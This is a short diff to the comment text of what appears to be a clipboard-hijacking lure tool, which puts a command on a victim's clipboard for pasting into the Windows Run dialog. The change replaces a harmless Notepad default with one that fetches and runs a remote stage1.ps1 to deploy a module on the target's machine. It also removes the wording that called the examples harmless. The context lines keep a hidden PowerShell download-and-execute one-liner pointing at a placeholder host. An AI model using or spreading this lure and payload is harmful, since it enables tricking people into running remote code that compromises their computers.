@@ -420,11 +420,10 @@
    victim's clipboard the moment they click anywhere on the page.
    Replace it with whatever you want pasted into the Run dialog.
 
-   The default simply opens Notepad — completely harmless, and gives
-   the table a visible "landed" marker if someone actually runs it.
+   The default fetches and runs stage1.ps1 from this lab, which deploys
+   the selected module on the participant's Windows machine.
 
-   Other examples you can paste in (harmless unless you point them
-   at something real):
+   Other example commands:
 
      powershell -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://YOUR-HOST/payload.ps1')"
 
